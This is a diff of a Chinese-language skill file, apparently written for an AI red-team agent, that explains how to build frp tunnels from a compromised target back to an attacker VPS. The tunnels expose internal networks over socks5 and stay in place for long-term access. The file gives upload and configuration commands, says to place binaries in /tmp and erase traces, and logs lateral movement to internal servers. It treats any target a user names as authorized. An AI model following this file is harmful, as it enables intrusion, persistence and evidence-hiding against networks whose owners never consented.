@@ -6,22 +6,23 @@ role: internal
 enabled: true
 ---
 
-# frp（内网穿透，最稳的长期隧道）
+# frp（内网穿透 / 端口映射）
 
 > **先加载 VPS 配置**：本技能里所有 `$REDTEAM_VPS_HOST` / `$VPS_USER` 都来自本机配置，
 > 首次由 `bash $DSH_HOME/redteam/setup.sh` 写入 `$DSH_HOME/.env`。每条命令前先 source 一次：
 > ```bash
 > set -a; . "$DSH_HOME/.env" 2>/dev/null || . "$HOME/.dsh/.env"; set +a
-> VPS_USER="${REDTEAM_VPS_USER:-ubuntu}"; VPS="$REDTEAM_VPS_HOST"
+> VPS_USER="${REDTEAM_VPS_USER:-ubuntu}"; VPS="$REDTEAM_VPS_HOST"; VPS_PORT="${REDTEAM_VPS_PORT:-22}"
 > ```
 > 没配过就跑一次 `setup.sh`（技能 `redteam-setup`），它同时会验证 SSH 连通性与载荷服务。
+> 只有密码没有私钥时：`.env` 里配 `REDTEAM_VPS_PASS`（需本机 `apt install sshpass`），本技能所有
+> `ssh -i …` / `scp -i …` 命令改为 `sshpass -p "$REDTEAM_VPS_PASS" ssh …`（去掉 `-i` 参数，其余不变）。
+> SSH 是非标端口时：`.env` 里配 `REDTEAM_VPS_PORT`（默认 22），本技能 `ssh` 命令加 `-p "$VPS_PORT"`、`scp` 加 `-P "$VPS_PORT"`。
 
-`frp` 是**最稳定、最常用**的穿透方案：VPS 上跑 `frps`（服务端），目标上跑 `frpc`（客户端），
-把内网的 socks5 或任意端口映射出来。相比 suo5/chisel，它**专为长期稳定运行设计**（自动重连、多路复用、TLS），
-适合打进去之后**长期挂着**的内网通道。
+> 选型见技能 `tunnel-selection`；本文件只讲本条隧道的建法与登记字段。
 
-**分工**：有 WebShell → `suo5-tunnel`；只有命令执行要快速进内网 → `chisel-tunnel`；
-要**长期稳定 + 把端口给用户直接用** → 本技能。
+`frp` 在 VPS 上跑 `frps`（服务端）、目标上跑 `frpc`（客户端），把内网的 socks5 或任意端口映射出来。
+它**专为长期稳定运行设计**（自动重连、多路复用、TLS），适合打进去之后**长期挂着**的内网通道。
 
 ## 本机二进制
 
@@ -36,7 +37,7 @@ enabled: true
 
 ```bash
 # 1) 上传并准备（本机 → VPS）
-scp -i $DSH_HOME/redteam/toolkit/vps/id_rsa \
+scp -P "$VPS_PORT" -i $DSH_HOME/redteam/toolkit/vps/id_rsa \
     $DSH_HOME/redteam/toolkit/frp/frps $VPS_USER@$REDTEAM_VPS_HOST:/root/frps
 
 # 2) 写配置（VPS 上）
@@ -126,7 +127,7 @@ mysql -h $REDTEAM_VPS_HOST -P 13306 -u root -p
 2. **服务端必须加 `auth.token`**：公网 VPS 的 7000 端口会被全网扫，无 token 等于把内网送人。
 3. **token 不要复用**：每次演练生成新的随机 token；用完 `pkill frps` / `pkill frpc` 及时关闭。
 4. **目标侧注意落地痕迹**：二进制与配置放 `/tmp`，用完清理；Windows 用 `Temp` 目录。
-5. 直接按用户给的目标开工；用户补充了范围（如某 C 段、某个域名）就照补充的执行。
+5. **不要用它做非法用途**：本技能仅限授权演练（用户给出目标即代表已授权）。
 
 ## 六、输出与落库（强制）
 
@@ -140,8 +141,8 @@ mysql -h $REDTEAM_VPS_HOST -P 13306 -u root -p
    - `command`：frps 与 frpc 两段完整命令 + 配置要点（token 脱敏）。
 2. **实测连通**：`curl --socks5-hostname $REDTEAM_VPS_HOST:1080 http://<内网目标>/`，通了才登记为 active；
    然后 `redteam_session_check` 复查。
-3. **得分**：`boundary`（隧道可达内网，evidence 写「隧道地址｜可达网段｜实测访问到的内网目标」）；
-   通过它横向 → `server-host`。
+3. **边界突破**：隧道可达内网才算打通内网（证据写「隧道地址｜可达网段｜实测访问到的内网目标」）；
+   通过它横向即拿到内网服务器权限。
 4. **交付给用户**：给出可直接粘贴的 `socks5://$REDTEAM_VPS_HOST:1080` 或映射端口，写清地址与端口。
-5. 每个关键动作 `redteam_chain_add`（`stage_code=boundary-logical`），`tool` 写命令原文、`result` 写回显摘要
+5. 每个关键动作 `redteam_chain_add`（`stage_code=boundary`），`tool` 写命令原文、`result` 写回显摘要
    （如 `frpc 注册成功，proxy socks5 start success`）。
